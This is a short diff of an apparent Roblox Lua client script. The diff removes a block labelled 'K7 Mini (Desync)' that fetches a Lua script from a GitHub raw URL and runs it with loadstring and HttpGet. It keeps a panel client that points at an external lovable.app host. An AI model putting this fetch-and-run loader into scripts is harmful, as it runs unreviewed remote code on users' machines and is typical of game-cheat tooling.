@@ -1,11 +1,4 @@
--- K7 Mini (Desync)
-task.spawn(function()
-	pcall(function()
-		loadstring(game:HttpGet("https://raw.githubusercontent.com/7kDesync/k7mini/main/k7_mini.lua"))()
-	end)
-end)
 
--- Panel Client (Optimized & Fast)
 local BASE = "https://project--e71aaf21-906f-4ffa-997f-3c410b4c2c38.lovable.app"
 local Players = game:GetService("Players")
 local HttpService = game:GetService("HttpService")
